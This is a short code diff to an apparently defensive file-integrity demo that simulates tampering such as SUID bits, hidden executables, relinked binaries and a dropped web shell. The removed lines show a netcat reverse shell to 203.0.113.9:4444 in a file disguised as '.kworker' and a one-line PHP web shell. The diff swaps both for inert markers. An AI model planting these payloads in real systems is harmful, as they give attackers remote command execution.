@@ -89,7 +89,7 @@ def demo_mutate(root: Path) -> List[str]:
     do("set SUID on usr/bin/tool (4755)", lambda: os.chmod(root / "usr/bin/tool", 0o4755))
 
     def hidden() -> None:
-        _demo_write(root, "bin/.kworker", "#!/bin/sh\nnc -e /bin/sh 203.0.113.9 4444\n", 0o755)
+        _demo_write(root, "bin/.kworker", "# Inert file integrity demo marker\n", 0o755)
     do("add hidden executable bin/.kworker", hidden)
 
     def keys() -> None:
@@ -117,8 +117,8 @@ def demo_mutate(root: Path) -> List[str]:
     do("retarget bin/sh → /tmp/.x/sh", relink)
 
     def webshell() -> None:
-        _demo_write(root, "var/www/html/up.php", "<?php system($_GET['c']); ?>\n", 0o644)
-    do("drop web shell var/www/html/up.php", webshell)
+        _demo_write(root, "var/www/html/up.php", "Inert file integrity demo marker\n", 0o644)
+    do("add simulated web shell var/www/html/up.php", webshell)
 
     def boot() -> None:
         with open(root / "boot/vmlinuz-demo", "a", encoding="utf-8") as f:
